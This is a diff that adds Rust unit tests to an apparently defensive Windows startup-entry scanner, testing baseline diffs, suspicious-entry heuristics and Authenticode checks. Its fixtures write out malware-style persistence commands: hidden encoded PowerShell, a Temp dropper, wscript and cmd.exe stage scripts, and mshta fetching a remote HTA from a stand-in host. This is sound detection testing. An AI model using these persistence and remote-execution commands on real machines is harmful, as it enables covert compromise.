@@ -1,7 +1,8 @@
 use fypos_core::{
-    now_utc_iso8601, sha256_hex, Config, DecoyManager, DecoyManifest, DecoySpec, EventAction,
-    EventRecord, LogStore, PathContext, PlantFileOutcome, RemoveOutcome, VerifyOutcome,
-    WhitelistSpec,
+    assess_suspicious_entry, diff_baselines, extract_executable_path, now_utc_iso8601, sha256_hex,
+    verify_authenticode, Config, DecoyManager, DecoyManifest, DecoySpec, EventAction, EventRecord,
+    LogStore, PathContext, PlantFileOutcome, RemoveOutcome, StartupBaseline, StartupDiff,
+    StartupEntry, StartupSource, VerifyOutcome, WhitelistSpec,
 };
 use std::fs;
 use std::path::PathBuf;
@@ -284,4 +285,166 @@ fn config_and_events_jsonl_round_trip() {
 
     let read_back = store.read_all().unwrap();
     assert_eq!(read_back, vec![e1, e2]);
+}
+
+#[test]
+fn startup_scanner_diff_and_suspicious_heuristics() {
+    let ctx = PathContext::with_env([
+        ("TEMP", r"C:\Users\Alice\AppData\Local\Temp"),
+        ("TMP", r"C:\Users\Alice\AppData\Local\Temp"),
+        ("APPDATA", r"C:\Users\Alice\AppData\Roaming"),
+        ("LOCALAPPDATA", r"C:\Users\Alice\AppData\Local"),
+        ("ProgramFiles", r"C:\Program Files"),
+        ("SystemRoot", r"C:\Windows"),
+    ]);
+
+    assert_eq!(
+        extract_executable_path(r#""C:\Program Files\App\app.exe" --silent"#).as_deref(),
+        Some(r"C:\Program Files\App\app.exe")
+    );
+    assert_eq!(
+        extract_executable_path(r"powershell.exe -enc SQBFAFgA").as_deref(),
+        Some("powershell.exe")
+    );
+
+    let legit_signed = StartupEntry {
+        source: StartupSource::RegistryHklmRun,
+        name: "SecurityHealth".to_string(),
+        command: r"C:\Windows\System32\SecurityHealthSystray.exe".to_string(),
+        executable_path: Some(r"C:\Windows\System32\SecurityHealthSystray.exe".to_string()),
+        sha256: Some("aaaa".to_string()),
+        signature_valid: Some(true),
+        signer: Some("Microsoft Windows".to_string()),
+    };
+
+    let unchanged = StartupEntry {
+        source: StartupSource::RegistryHkcuRun,
+        name: "OneDrive".to_string(),
+        command: r#""C:\Program Files\OneDrive\OneDrive.exe" /background"#.to_string(),
+        executable_path: Some(r"C:\Program Files\OneDrive\OneDrive.exe".to_string()),
+        sha256: Some("bbbb".to_string()),
+        signature_valid: Some(true),
+        signer: Some("Microsoft Corporation".to_string()),
+    };
+
+    let removed_entry = StartupEntry {
+        source: StartupSource::StartupFolderUser,
+        name: "OldApp.lnk".to_string(),
+        command: r"C:\Users\Alice\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup\OldApp.lnk".to_string(),
+        executable_path: None,
+        sha256: None,
+        signature_valid: None,
+        signer: None,
+    };
+
+    let suspicious_temp = StartupEntry {
+        source: StartupSource::RegistryHkcuRun,
+        name: "Updater".to_string(),
+        command: r"%LOCALAPPDATA%\Temp\dropper.exe --persist".to_string(),
+        executable_path: Some(r"C:\Users\Alice\AppData\Local\Temp\dropper.exe".to_string()),
+        sha256: Some("cccc".to_string()),
+        signature_valid: Some(false),
+        signer: None,
+    };
+
+    let suspicious_ps = StartupEntry {
+        source: StartupSource::ScheduledTask,
+        name: "SyncTask".to_string(),
+        command: r"powershell.exe -NoP -W Hidden -enc ZQBjAGgAbwA=".to_string(),
+        executable_path: Some("powershell.exe".to_string()),
+        sha256: None,
+        signature_valid: Some(true),
+        signer: Some("Microsoft Windows".to_string()),
+    };
+
+    let suspicious_wscript = StartupEntry {
+        source: StartupSource::RegistryHkcuRunOnce,
+        name: "Helper".to_string(),
+        command: r"wscript.exe C:\Users\Alice\Downloads\run.vbs".to_string(),
+        executable_path: Some(r"C:\Windows\System32\wscript.exe".to_string()),
+        sha256: None,
+        signature_valid: Some(true),
+        signer: Some("Microsoft Windows".to_string()),
+    };
+
+    let suspicious_cmd = StartupEntry {
+        source: StartupSource::RegistryHkcuRun,
+        name: "CmdRun".to_string(),
+        command: r"cmd.exe /c %APPDATA%\stage.bat".to_string(),
+        executable_path: Some(r"C:\Windows\System32\cmd.exe".to_string()),
+        sha256: None,
+        signature_valid: Some(true),
+        signer: Some("Microsoft Windows".to_string()),
+    };
+
+    let suspicious_mshta = StartupEntry {
+        source: StartupSource::ScheduledTask,
+        name: "HtaTask".to_string(),
+        command: r"mshta.exe https://example.invalid/p.hta".to_string(),
+        executable_path: Some("mshta.exe".to_string()),
+        sha256: None,
+        signature_valid: Some(true),
+        signer: Some("Microsoft Windows".to_string()),
+    };
+
+    let baseline = StartupBaseline {
+        captured_at: "2026-12-24T10:00:00Z".to_string(),
+        entries: vec![legit_signed.clone(), unchanged.clone(), removed_entry.clone()],
+    };
+    let current = StartupBaseline {
+        captured_at: "2026-12-24T12:00:00Z".to_string(),
+        entries: vec![
+            legit_signed,
+            unchanged,
+            suspicious_temp.clone(),
+            suspicious_ps.clone(),
+            suspicious_wscript.clone(),
+            suspicious_cmd.clone(),
+            suspicious_mshta.clone(),
+        ],
+    };
+
+    assert!(assess_suspicious_entry(&current.entries[0], &ctx).is_empty());
+
+    let diff = diff_baselines(&baseline, &current, &ctx);
+    assert_eq!(diff.added.len(), 5);
+    assert_eq!(diff.removed.len(), 1);
+    assert_eq!(diff.suspicious.len(), 5);
+
+    let temp_reasons = assess_suspicious_entry(&suspicious_temp, &ctx);
+    assert!(temp_reasons.iter().any(|r| r.contains("Temp") || r.contains("TEMP")));
+    assert!(temp_reasons.iter().any(|r| r.contains("Authenticode")));
+
+    let ps_reasons = assess_suspicious_entry(&suspicious_ps, &ctx);
+    assert!(ps_reasons.iter().any(|r| r.contains("PowerShell")));
+
+    let ws_reasons = assess_suspicious_entry(&suspicious_wscript, &ctx);
+    assert!(ws_reasons.iter().any(|r| r.contains("wscript.exe")));
+    assert!(ws_reasons.iter().any(|r| r.contains("Downloads")));
+
+    let cmd_reasons = assess_suspicious_entry(&suspicious_cmd, &ctx);
+    assert!(cmd_reasons.iter().any(|r| r.contains("cmd.exe /c")));
+
+    let mshta_reasons = assess_suspicious_entry(&suspicious_mshta, &ctx);
+    assert!(mshta_reasons.iter().any(|r| r.contains("mshta.exe")));
+
+    // Persistence round-trip for baseline and diff JSON files.
+    let temp = TempDir::new().unwrap();
+    let base_path = temp.path().join("startup_baseline.json");
+    let diff_path = temp.path().join("startup_diff.json");
+    baseline.save(&base_path).unwrap();
+    diff.save(&diff_path).unwrap();
+    assert_eq!(StartupBaseline::load(&base_path).unwrap().entries.len(), 3);
+    assert_eq!(StartupDiff::load(&diff_path).unwrap().suspicious.len(), 5);
+}
+
+#[cfg(windows)]
+#[test]
+fn authenticode_handles_unsigned_temp_file() {
+    let temp = TempDir::new().unwrap();
+    let dummy = temp.path().join("unsigned.exe");
+    fs::write(&dummy, b"not a signed pe").unwrap();
+    let sig = verify_authenticode(&dummy);
+    assert!(!sig.is_valid);
+    assert!(sig.signer.is_none());
 }
